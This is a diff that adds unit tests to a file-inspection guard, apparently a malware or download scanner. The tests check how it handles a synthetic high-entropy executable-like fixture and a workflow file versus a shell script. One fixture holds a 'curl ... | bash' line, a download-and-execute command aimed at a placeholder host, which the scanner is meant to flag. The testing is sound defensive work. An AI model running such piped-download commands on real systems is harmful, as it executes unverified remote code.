@@ -26,6 +26,23 @@ class GuardTests(unittest.TestCase):
         r=self.inspect(p)
         self.assertEqual(r.sha256,hashlib.sha256(data).hexdigest());self.assertEqual(r.size,len(data));self.assertEqual(r.status,"hash_only")
         self.assertFalse(r.confirmed)
+    def test_entropy_alone_does_not_trigger_monitor_review(self):
+        # Synthetic PE-like fixture with high-entropy bytes; not executable.
+        p=self.downloads/"compressed.bin";p.write_bytes(b"MZ"+bytes(range(256))*1024)
+        r=self.inspect(p)
+        self.assertEqual(r.status,"hash_only")
+        self.assertTrue(any("Advisory: High sample entropy" in i for i in r.evidence))
+        self.assertFalse(r.confirmed)
+    def test_workflow_context_advisory_but_script_still_review(self):
+        content=b"curl https://example.invalid/demo | bash\n"
+        p=self.downloads/"workflow.yml";p.write_bytes(content)
+        r=self.inspect(p)
+        self.assertEqual(r.status,"hash_only");self.assertTrue(any("Advisory: download then execute" in i for i in r.evidence))
+        script=self.downloads/"script.sh";script.write_bytes(content)
+        self.assertEqual(self.inspect(script).status,"review")
+        class Detected(core.Engine):
+            def scan(self,f,cancel,size):return core.EngineResult("detected","Synthetic.Confirmed.Fixture")
+        self.assertTrue(self.inspect(p,Detected()).confirmed)
     def test_eicar_hash_route_uses_benign_fixture(self):
         data=b"x"*68;p=self.downloads/"fixture.txt";p.write_bytes(data)
         with patch.object(core,"EICAR_SHA",hashlib.sha256(data).hexdigest()),patch.object(core,"SIGNATURES",{hashlib.sha256(data).hexdigest():"Synthetic benign test"}):
